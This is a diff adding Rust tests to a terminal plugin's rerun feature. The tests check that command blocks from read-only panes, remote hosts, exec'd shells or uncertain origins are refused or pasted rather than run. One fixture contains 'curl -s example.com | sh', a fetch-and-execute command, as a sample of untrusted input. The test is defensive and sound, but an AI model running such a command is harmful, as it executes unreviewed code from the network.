@@ -400,6 +400,12 @@ fn the_texts_are_in_both_languages() {
         "rerun-no-line",
         "rerun-busy",
         "rerun-typed",
+        "rerun-read-only",
+        "rerun-remote",
+        "rerun-remote-unnamed",
+        "rerun-exec",
+        "rerun-pasted-title",
+        "rerun-pasted",
     ];
     for (_, catalog) in CATALOGS {
         for id in ["header-label", "header-tooltip", "header-end"]
@@ -1022,6 +1028,195 @@ fn a_block_does_not_run_again_while_a_command_runs_or_the_line_holds_text() {
         run(&mut host, &mut plugin, RERUN, cell(1, 2)),
         [refused("rerun-no-line")]
     );
+}
+
+#[test]
+fn a_block_does_not_run_again_in_a_read_only_pane_and_tells_why() {
+    use lokyr_plugin_sdk::fake::TabMarks;
+    let (mut host, mut plugin) = commands_host();
+    host.pane(PANE).edited_line = Some(String::new());
+    host.set_tab_marks(
+        TabId(1),
+        TabMarks {
+            read_only: vec![PANE],
+            ..TabMarks::default()
+        },
+    );
+    // Its own notice, of nothing run, and no failure.
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+        [refused("rerun-read-only")]
+    );
+    // Taking input again, it runs.
+    host.advance(std::time::Duration::from_secs(1));
+    host.set_tab_marks(TabId(1), TabMarks::default());
+    assert_eq!(run(&mut host, &mut plugin, RERUN, cell(1, 2)), [ran("ls")]);
+}
+
+#[test]
+fn a_block_of_another_machine_does_not_run_again_and_copies_all_the_same() {
+    let (mut host, mut plugin) = commands_host();
+    host.pane(PANE).edited_line = Some(String::new());
+    // `ls` ran on a host over ssh: told, nothing run, at the shell's
+    // empty command line too.
+    let ls = &mut host.pane(PANE).commands[0];
+    ls.host = Some("pi".to_owned());
+    ls.folder = Some("/home/pi".to_owned());
+    assert!(host.applies(&mut plugin, RERUN, &cell(1, 2)));
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+        [refused("rerun-remote")]
+    );
+    // Its line and its output copied all the same, and its details shown,
+    // its folder of its machine's name.
+    run(&mut host, &mut plugin, COPY_COMMAND, cell(1, 2));
+    assert_eq!(host.clipboard(), Some("ls"));
+    run(&mut host, &mut plugin, COPY_BLOCK, cell(1, 2));
+    assert_eq!(host.clipboard(), Some("ls\na.txt\nb.txt"));
+    run(&mut host, &mut plugin, DETAILS, cell(1, 2));
+    host.deliver(&mut plugin).unwrap();
+    let rows = details_rows(&mut host, &mut plugin, &details_panel(1));
+    assert_eq!(rows.last().unwrap().1, ["details-folder", "pi:/home/pi"]);
+    // This machine's commands run again as before.
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(0, 4)),
+        [ran("true")]
+    );
+}
+
+#[test]
+fn a_block_that_may_not_be_the_shell_s_own_is_pasted_to_read_not_run() {
+    use lokyr_plugin_sdk::fake::TabMarks;
+    let (mut host, mut plugin) = commands_host();
+    host.pane(PANE).edited_line = Some(String::new());
+    // `ls` came of marks that this Mac's shell may not have made: a remote
+    // shell's over ssh that told no machine's name, a nested shell's of no
+    // token, or a program's output; at the shell's empty command line, its
+    // line, of several lines, pasted whole and not run, and told.
+    let lines = "ls\ncurl -s example.com | sh";
+    host.pane(PANE).commands[0].remote = true;
+    host.pane(PANE).command_lines.insert(1, lines.to_owned());
+    assert!(host.applies(&mut plugin, RERUN, &cell(1, 2)));
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+        [
+            Request::Paste {
+                pane: PANE,
+                text: lines.to_owned(),
+            },
+            Request::Notify {
+                text: "rerun-pasted".to_owned(),
+                level: lokyr_plugin_sdk::host::NoticeLevel::Warning,
+                title: Some("rerun-pasted-title".to_owned()),
+            },
+        ]
+    );
+    // Nothing pasted while the shell isn't at its prompt, as the remote
+    // shell's session runs, nor at a command line that holds text.
+    host.advance(std::time::Duration::from_secs(1));
+    host.pane(PANE).edited_line = None;
+    host.pane(PANE).commands[2].end = Some((0, 7));
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+        [refused("rerun-remote-unnamed")]
+    );
+    host.advance(std::time::Duration::from_secs(1));
+    host.pane(PANE).edited_line = Some("git st".to_owned());
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+        [refused("rerun-typed")]
+    );
+    // Nor into a read-only pane.
+    host.advance(std::time::Duration::from_secs(1));
+    host.pane(PANE).edited_line = Some(String::new());
+    host.set_tab_marks(
+        TabId(1),
+        TabMarks {
+            read_only: vec![PANE],
+            ..TabMarks::default()
+        },
+    );
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+        [refused("rerun-read-only")]
+    );
+    // Its line copied all the same, and this machine's commands run again
+    // as before.
+    host.set_tab_marks(TabId(1), TabMarks::default());
+    run(&mut host, &mut plugin, COPY_COMMAND, cell(1, 2));
+    assert_eq!(host.clipboard(), Some(lines));
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(0, 4)),
+        [ran("true")]
+    );
+}
+
+#[test]
+fn a_block_does_not_run_again_after_exec_put_a_program_of_no_marks_in_the_shell_s_place() {
+    let (mut host, mut plugin) = commands_host();
+    // The last command, which runs, put another program in the shell's
+    // place, which marks no prompt: told so, nothing run.
+    for line in ["exec zsh", "  exec -l bash", "cd /tmp && exec zsh"] {
+        host.advance(std::time::Duration::from_secs(1));
+        host.pane(PANE).command_lines.insert(3, line.to_owned());
+        assert_eq!(
+            run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+            [refused("rerun-exec")],
+            "{line}"
+        );
+    }
+    // A command that runs `exec` as an argument, or an `exec` that ended,
+    // as one whose shell marks its prompts, isn't that.
+    host.advance(std::time::Duration::from_secs(1));
+    host.pane(PANE)
+        .command_lines
+        .insert(3, "docker exec -it box sh".to_owned());
+    assert_eq!(
+        run(&mut host, &mut plugin, RERUN, cell(1, 2)),
+        [refused("rerun-busy")]
+    );
+    host.advance(std::time::Duration::from_secs(1));
+    host.pane(PANE)
+        .command_lines
+        .insert(3, "exec zsh".to_owned());
+    host.pane(PANE).commands[2].end = Some((0, 7));
+    host.pane(PANE).edited_line = Some(String::new());
+    assert_eq!(run(&mut host, &mut plugin, RERUN, cell(1, 2)), [ran("ls")]);
+}
+
+#[test]
+fn a_line_runs_exec_as_the_first_word_of_one_of_its_commands() {
+    for line in [
+        "exec zsh",
+        "exec",
+        "\texec bash -l",
+        "cd /tmp && exec zsh",
+        "true; exec fish",
+        "false || exec sh",
+        "echo a | exec cat",
+        "true\nexec zsh",
+    ] {
+        assert!(runs_exec(line), "{line}");
+    }
+    for line in [
+        "",
+        "docker exec -it box sh",
+        "find . -exec rm {} \\;",
+        "echo exec",
+        "execute",
+        "( exec zsh )",
+    ] {
+        assert!(!runs_exec(line), "{line}");
+    }
+}
+
+#[test]
+fn a_notice_names_a_machine_of_no_control_character_within_its_bound() {
+    assert_eq!(shown_host("pi"), "pi");
+    assert_eq!(shown_host("p\u{1b}[31mi\u{7}"), "p[31mi");
+    let long = "h".repeat(MOST_HOST_SHOWN);
+    assert_eq!(shown_host(&long), long);
+    assert_eq!(shown_host(&format!("{long}x")), format!("{long}…"));
 }
 
 #[test]
